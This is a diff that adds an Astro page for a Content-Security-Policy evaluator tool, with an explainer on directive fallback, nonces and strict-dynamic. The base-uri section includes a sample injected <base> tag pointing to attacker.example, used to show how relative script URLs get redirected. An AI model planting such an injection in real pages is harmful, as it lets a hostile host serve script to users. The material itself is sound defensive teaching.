@@ -1,0 +1,135 @@
+---
+import Tool from "../layouts/Tool.astro";
+import ToolWorkbench from "../components/ToolWorkbench.astro";
+import ToolExplainer from "../components/ToolExplainer.astro";
+
+const coverage = [
+  {
+    title: "The directives that do not fall back",
+    body: "base-uri, frame-ancestors and form-action inherit nothing from default-src. Leave them out and they are unrestricted, however strict the rest of the policy looks. This is where most real CSP gaps are, and a policy can score well everywhere else while leaving all three open.",
+  },
+  {
+    title: "It knows when unsafe-inline is inert",
+    body: "In any browser that understands nonces, 'unsafe-inline' is ignored entirely when a nonce or hash is also present — so the same token is a critical hole in one policy and a harmless compatibility shim in another. Reporting both the same way would be a false positive, so this checks for the nonce before deciding.",
+  },
+  {
+    title: "Typos are reported, because browsers do not report them",
+    body: "An unrecognised directive is silently ignored. Write frame-ancestor instead of frame-ancestors and you have no clickjacking protection, no error in the console, and nothing anywhere to tell you. Every directive name is checked against the specification.",
+  },
+  {
+    title: "strict-dynamic, explained rather than scored",
+    body: "When 'strict-dynamic' is present, browsers discard every host and scheme source in that directive and trust flows from the nonce instead. That is the recommended modern shape, and it means the domain allowlist you are maintaining is doing nothing. The tool says so rather than quietly grading the list.",
+  },
+];
+
+const explainer = {
+  title: "What a Content-Security-Policy actually does",
+  intro:
+    "CSP is a response header that tells the browser which resources this page is allowed to load and run. Its real purpose is narrow: it is a second line of defence for when your output encoding has already failed and an attacker has got markup onto the page. A good policy makes that injected markup inert.",
+  sections: [
+    {
+      heading: "Directives and sources",
+      body: "A policy is a list of directives separated by semicolons. Each names a resource type and the origins it may come from. Alongside real origins there are quoted keywords: 'self' for the page's own origin, 'none' for nothing at all, and the two that undo most of the protection — 'unsafe-inline' and 'unsafe-eval'.",
+      example: `Content-Security-Policy:
+  default-src 'self';
+  script-src 'self' https://cdn.example.com;
+  object-src 'none';
+  base-uri 'none';
+  frame-ancestors 'none'`,
+    },
+    {
+      heading: "default-src is a fallback, not a default",
+      body: "It applies only to directives that are absent and that are defined to fall back to it. Fetch directives — script-src, style-src, img-src, connect-src and the rest — do fall back. Four important ones do not: base-uri, frame-ancestors, form-action and sandbox. Omitting those leaves them completely unrestricted no matter what default-src says, and that asymmetry is the single most common source of gaps in policies that otherwise look careful.",
+      example: `falls back to default-src     script-src, style-src, img-src,
+                              connect-src, font-src, media-src,
+                              object-src, frame-src, worker-src
+
+does NOT fall back            base-uri
+                              frame-ancestors
+                              form-action
+                              sandbox`,
+    },
+    {
+      heading: "Why base-uri matters more than it looks",
+      body: "A single injected <base> tag changes where every relative URL on the page resolves to. Your own script tags, written by your own templates and permitted by your own script-src, now load from the attacker's host. The policy appears to be satisfied the whole time. base-uri 'none' costs nothing and closes it, and it is left out of most policies.",
+      example: `<!-- injected -->
+<base href="https://attacker.example/">
+
+<!-- your own, unchanged, now fetched from the attacker -->
+<script src="/js/app.js"></script>`,
+    },
+    {
+      heading: "Nonces beat allowlists",
+      body: "An allowlist of domains fails in two ways: any listed host with a JSONP endpoint or a vulnerable library version becomes a bypass, and the list grows until nobody dares remove anything. A nonce is a fresh random value per response, echoed on the script tags you intend to run. Injected script cannot carry it, so it does not execute — regardless of which origin it came from. Add 'strict-dynamic' and scripts loaded by trusted scripts inherit the trust, which is what makes the pattern workable with bundlers.",
+      example: `Content-Security-Policy:
+  script-src 'nonce-r4nd0mP3rReQu3st' 'strict-dynamic'
+             'unsafe-inline' https:;
+
+<script nonce="r4nd0mP3rReQu3st" src="/app.js"></script>
+
+'unsafe-inline' and https: are ignored by modern browsers here —
+they are only there for ones that do not understand nonces`,
+    },
+    {
+      heading: "It is a second line of defence, not the first",
+      body: "CSP does not fix an injection, it limits what the injection can do. Contextual output encoding, a templating engine that escapes by default, and validated input are still what prevent the hole. A strict CSP is what stops that hole becoming account takeover on the day one of them fails — which is why it is worth having even on an application you believe has no XSS.",
+    },
+  ],
+};
+---
+
+<Tool slug="csp-evaluator">
+  <span slot="intro">
+    Paste a Content-Security-Policy header and find out what it really enforces.
+    The interesting findings are rarely a syntax error — they are the directives
+    that inherit nothing from default-src, and the tokens that quietly undo
+    everything else in the policy.
+  </span>
+
+  <ToolWorkbench
+    slot="tool"
+    label="Content-Security-Policy header value"
+    placeholder={`default-src 'self'; script-src 'self' 'unsafe-inline' https://cdn.example.com; style-src 'self' 'unsafe-inline'; img-src 'self' data:\n\nThe header name can be included or left off. Report-Only is detected either way.`}
+    accept=".txt,.conf,text/plain"
+    runLabel="Evaluate"
+  />
+
+  <section class="mx-auto max-w-5xl px-6 py-16">
+    <h2 class="text-3xl font-semibold tracking-tight text-ink-900">What it checks</h2>
+    <p class="mt-3 max-w-2xl text-base leading-relaxed text-ink-600">
+      A CSP is easy to write and hard to write well, mostly because the parts
+      that fail are silent.
+    </p>
+    <div class="mt-10 grid gap-6 sm:grid-cols-2">
+      {
+        coverage.map((item) => (
+          <div class="rounded-2xl border border-ink-200 bg-white p-6 shadow-sm">
+            <h3 class="text-base font-semibold tracking-tight text-ink-900">{item.title}</h3>
+            <p class="mt-2 text-sm leading-relaxed text-ink-600">{item.body}</p>
+          </div>
+        ))
+      }
+    </div>
+  </section>
+
+  <ToolExplainer
+    title={explainer.title}
+    intro={explainer.intro}
+    sections={explainer.sections}
+  />
+</Tool>
+
+<script>
+  import { mountWorkbench } from "../lib/tools/workbench";
+  import { analyzeCsp } from "../lib/tools/csp";
+
+  const root = document.querySelector<HTMLElement>("[data-tool-root]");
+  if (root) {
+    mountWorkbench({
+      root,
+      toolName: "CSP Evaluator",
+      analyze: analyzeCsp,
+      exportName: "csp-report",
+    });
+  }
+</script>
